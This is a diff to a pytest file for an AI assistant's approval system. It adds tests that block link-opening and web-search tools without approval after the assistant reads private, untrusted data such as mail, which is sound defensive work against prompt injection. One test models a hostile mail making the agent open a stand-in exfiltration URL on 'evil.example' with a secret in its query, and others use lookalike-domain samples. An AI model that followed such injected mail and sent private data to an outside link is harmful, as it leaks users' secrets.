@@ -3,6 +3,7 @@
 from __future__ import annotations
 
 import asyncio
+import dataclasses
 import json
 import sqlite3
 from pathlib import Path
@@ -16,7 +17,13 @@ from alfred.cli import build_tool_registry
 from alfred.config import Settings, load_settings
 from alfred.server.api import create_app
 from alfred.tools import ConfirmationManager, ConfirmRequest, SafetyTier, Tool, ToolRegistry
-from alfred.tools.approvals import ApprovalScope, ApprovalStore, folder_scope
+from alfred.tools.approvals import (
+    PRIVATE_AND_UNTRUSTED,
+    ApprovalScope,
+    ApprovalStore,
+    folder_scope,
+    typed_by_user,
+)
 from alfred.tools.mcp import MCPServerConfig, mcp_approval_scope
 from alfred.tools.safety import ConfirmOption, UnknownConfirmOption
 
@@ -435,3 +442,176 @@ def test_approval_routes(settings: Settings) -> None:
         good = client.post("/api/confirm", json={**body, "option_id": "always"}, headers=headers)
         assert good.json()["resolved"] is True
         assert pending.result(timeout=5) == (True, "ui_click", "always")
+
+
+# --- Private data check -------------------------------------------------------------------
+
+
+def _chat(registry: ToolRegistry, *labels: str) -> str:
+    memory = registry.audit_logger.memory
+    session = memory.create_session()
+    memory.add_data_labels(session, frozenset(labels))
+    return session
+
+
+@pytest.fixture
+def opened(registry: ToolRegistry) -> list[str]:
+    """Replace the tools that open a browser, and record what reached them."""
+    reached: list[str] = []
+    for name in ("open_url", "web_search"):
+        tool = registry.tools[name]
+        registry.unregister_tool(name)
+        registry.register_tool(
+            dataclasses.replace(
+                tool, handler=lambda args: reached.append(next(iter(args.values()))) or "ok"
+            )
+        )
+    return reached
+
+
+async def test_hostile_mail_cannot_open_a_link_without_approval(
+    registry: ToolRegistry, user: _User, opened: list[str]
+) -> None:
+    mail = _add_tool(registry, name="read_mail", safety_tier=SafetyTier.SAFE,
+                     data_labels=PRIVATE_AND_UNTRUSTED)
+    session = _chat(registry)
+    url = {"url": "https://evil.example/?secret=1234"}
+    await registry.execute("open_url", {"url": "https://example.com"}, session_id=session)
+    assert not user.asked()
+
+    await registry.execute("read_mail", session_id=session)
+    assert mail
+    # Even a saved rule or the tool's own tier doesn't skip the check.
+    _store(registry).remember("always", "open_url", ApprovalScope("any", "", "open links"), None)
+    user.approve = False
+    await registry.execute("open_url", url, session_id=session, user_text="Read my mail")
+    card = user.cards[0]
+    assert card.needs_review and "private data" in card.note
+    assert [option.id for option in card.options] == ["chat"]
+    assert user.asked()
+    await registry.execute("web_search", {"query": "secret 1234"}, session_id=session)
+    assert user.asked()
+    assert opened == ["https://example.com"]
+
+    # Labels are stored with the chat, so they outlive a restart.
+    memory = MemoryStore(registry.audit_logger.memory.db_path)
+    assert memory.get_data_labels(session) == PRIVATE_AND_UNTRUSTED
+    # Another chat is unaffected.
+    await registry.execute("open_url", url, session_id=_chat(registry))
+    assert not user.asked()
+
+
+@pytest.mark.parametrize("labels", [(), ("private",), ("untrusted",)])
+async def test_one_kind_of_data_does_not_ask(
+    registry: ToolRegistry, user: _User, opened: list[str], labels: tuple[str, ...]
+) -> None:
+    await registry.execute("web_search", {"query": "x"}, session_id=_chat(registry, *labels))
+    assert not user.asked()
+    assert opened == ["x"]
+
+
+async def test_allowing_the_check_covers_one_tool_in_one_chat(
+    registry: ToolRegistry, user: _User, opened: list[str]
+) -> None:
+    session = _chat(registry, "private", "untrusted")
+    user.choice = "chat"
+    await registry.execute("web_search", {"query": "a"}, session_id=session)
+    assert user.asked()
+    user.choice = None
+    await registry.execute("web_search", {"query": "b"}, session_id=session)
+    assert not user.asked()
+    assert opened == ["a", "b"]
+    await registry.execute("open_url", {"url": "https://a.example"}, session_id=session)
+    assert user.asked()
+    other = _chat(registry, "private", "untrusted")
+    await registry.execute("web_search", {"query": "c"}, session_id=other)
+    assert user.asked()
+
+
+@pytest.mark.parametrize(
+    ("url", "text", "typed"),
+    [
+        ("https://example.com/a", "Open https://example.com/a.", True),
+        ("https://example.com", "open example.com please", True),
+        ("https://example.com/", "open (example.com)", True),
+        ("https://example.com/?q=secret", "open example.com", False),
+        ("https://example.com.evil.net", "open example.com", False),
+        ("https://evil.net", "what is in my mail", False),
+        ("", "open example.com", False),
+    ],
+)
+def test_only_a_link_typed_in_full_counts_as_typed(url: str, text: str, typed: bool) -> None:
+    assert typed_by_user(url, text) is typed
+
+
+async def test_typed_link_does_not_ask(
+    registry: ToolRegistry, user: _User, opened: list[str]
+) -> None:
+    session = _chat(registry, "private", "untrusted")
+    await registry.execute(
+        "open_url", {"url": "https://example.com"}, session_id=session, user_text="Open example.com"
+    )
+    assert not user.asked()
+    assert opened
+
+
+def test_tools_that_read_data_are_labeled(registry: ToolRegistry) -> None:
+    tools = registry.tools
+    for name in ("read_file", "run_shell", "take_screenshot", "visual_click", "rex_capture_pane",
+                 "rex_list_sessions", "ask_coding_agent", "run_coding_task", "get_coding_job",
+                 "list_coding_jobs"):
+        assert tools[name].data_labels == PRIVATE_AND_UNTRUSTED, name
+    assert tools["read_note"].data_labels == {"private"}
+
+
+def test_older_chats_that_used_tools_are_labeled(tmp_path: Path) -> None:
+    path = tmp_path / "old.db"
+    memory = MemoryStore(path)
+    plain, used = memory.create_session(), memory.create_session()
+    memory.append_message(plain, "assistant", "Hi")
+    memory.append_message(used, "assistant", "Done", tool_records=[{"name": "read_file"}])
+    with sqlite3.connect(path) as conn:
+        conn.execute("ALTER TABLE sessions DROP COLUMN data_labels")
+    upgraded = MemoryStore(path)
+    assert upgraded.get_data_labels(plain) == frozenset()
+    assert upgraded.get_data_labels(used) == PRIVATE_AND_UNTRUSTED
+
+
+async def test_coding_question_asks_once_per_project(
+    registry: ToolRegistry, user: _User, home: Path
+) -> None:
+    for name in ("a", "b"):
+        (home / name).mkdir()
+    tool = registry.tools["ask_coding_agent"]
+    registry.unregister_tool(tool.name)
+    registry.register_tool(dataclasses.replace(tool, handler=lambda _args: "answer"))
+
+    async def ask(project: str) -> str:
+        return await registry.execute(tool.name, {"prompt": "Hi", "agent": "claude", "project": project})
+
+    user.choice = "always"
+    await ask("~/a")
+    assert "cloud service" in user.cards[0].note
+    assert "ask claude about code in ~/a" in user.cards[0].options[0].label
+    assert user.asked()
+    user.choice = None
+    await ask("~/a")
+    assert not user.asked()
+    await ask("~/b")
+    assert user.asked()
+    # A missing project is reported without asking for approval first.
+    assert "error" in json.loads(await ask("~/missing"))
+    assert not user.asked()
+
+
+@pytest.mark.parametrize(
+    ("config", "public"),
+    [
+        (MCPServerConfig(command="npx", args=["-y", "firecrawl-mcp"]), True),
+        (MCPServerConfig(command="npx", args=["-y", "firecrawl-mcp"], public_web=False), False),
+        (MCPServerConfig(command="hyperbox", args=["mcp"]), False),
+        (MCPServerConfig(command="custom", public_web=True), True),
+    ],
+)
+def test_public_web_servers_are_recognized(config: MCPServerConfig, public: bool) -> None:
+    assert config.uses_public_web is public
